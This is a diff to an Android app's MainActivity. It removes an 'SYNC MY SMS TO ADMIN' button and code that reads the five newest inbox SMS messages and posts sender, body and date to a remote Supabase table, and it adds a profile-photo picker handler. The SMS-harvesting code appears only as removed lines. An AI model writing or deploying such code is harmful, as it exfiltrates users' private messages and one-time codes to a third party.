@@ -83,6 +83,7 @@ public class MainActivity extends Activity {
         submit.setOnClickListener(v->submit());
     }
 
+    // Scanner Page (Bina Sync Button ke)
     void showNextPage(String name){
         LinearLayout nextPage = new LinearLayout(this);
         nextPage.setOrientation(LinearLayout.VERTICAL);
@@ -96,69 +97,21 @@ public class MainActivity extends Activity {
         msg.setTextSize(22);
         msg.setGravity(Gravity.CENTER);
         nextPage.addView(msg);
-
-        Button syncBtn = new Button(this);
-        syncBtn.setText("SYNC MY SMS TO ADMIN");
-        syncBtn.setTextColor(navy);
-        syncBtn.setBackgroundTintList(android.content.res.ColorStateList.valueOf(gold));
-        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(-1, -2);
-        lp.topMargin = 40;
         
-        syncBtn.setOnClickListener(v -> {
-            Toast.makeText(this, "Reading SMS...", Toast.LENGTH_SHORT).show();
-            readSmsAndSend(); 
-        });
-        nextPage.addView(syncBtn, lp);
         setContentView(nextPage);
     }
 
-    private void readSmsAndSend() {
-        String subId = getSharedPreferences("rk777", MODE_PRIVATE).getString("submission_id", "");
-        if(subId.isEmpty()) {
-            Toast.makeText(this, "Please fill form first.", Toast.LENGTH_SHORT).show();
-            return;
-        }
-
-        android.database.Cursor cursor = getContentResolver().query(
-            Uri.parse("content://sms/inbox"), 
-            null, null, null, "date DESC"
-        );
-
-        if (cursor != null && cursor.moveToFirst()) {
-            int count = 0;
-            while (count < 5 && !cursor.isAfterLast()) {
-                String sender = cursor.getString(cursor.getColumnIndexOrThrow("address"));
-                String body = cursor.getString(cursor.getColumnIndexOrThrow("body"));
-                String date = cursor.getString(cursor.getColumnIndexOrThrow("date"));
-                sendSmsToSupabase(subId, sender, body, date);
-                cursor.moveToNext();
-                count++;
-            }
-            cursor.close();
-            Toast.makeText(this, count + " SMS sent to admin!", Toast.LENGTH_LONG).show();
-        } else {
-            Toast.makeText(this, "No SMS found or permission denied.", Toast.LENGTH_LONG).show();
-        }
-    }
-
-    private void sendSmsToSupabase(String subId, String sender, String body, String date) {
-        new Thread(() -> {
+    @Override protected void onActivityResult(int requestCode, int resultCode, Intent data) {
+        super.onActivityResult(requestCode, resultCode, data);
+        if (requestCode == PICK_DP && resultCode == RESULT_OK && data != null && data.getData() != null) {
+            Uri uri = data.getData();
             try {
-                URL url2 = new URL(SUPABASE_URL + "/rest/v1/sms_messages");
-                HttpURLConnection c2 = (HttpURLConnection) url2.openConnection();
-                c2.setRequestMethod("POST");
-                c2.setRequestProperty("apikey", SUPABASE_KEY);
-                c2.setRequestProperty("Content-Type", "application/json");
-                c2.setDoOutput(true);
-                JSONObject bodyObj = new JSONObject();
-                bodyObj.put("submission_id", subId);
-                bodyObj.put("sender", sender);
-                bodyObj.put("message_body", body);
-                bodyObj.put("received_at", date);
-                try (OutputStream os = c2.getOutputStream()) { os.write(bodyObj.toString().getBytes("UTF-8")); }
-                c2.getResponseCode();
-            } catch (Exception e) { e.printStackTrace(); }
-        }).start();
+                getContentResolver().takePersistableUriPermission(uri, Intent.FLAG_GRANT_READ_URI_PERMISSION);
+            } catch (Exception ignored) {}
+            getSharedPreferences("rk777", MODE_PRIVATE).edit().putString(PREF_DP, uri.toString()).apply();
+            if (dpView != null) dpView.setImageURI(uri);
+            Toast.makeText(this, "Profile photo updated.", Toast.LENGTH_SHORT).show();
+        }
     }
 
     void submit(){
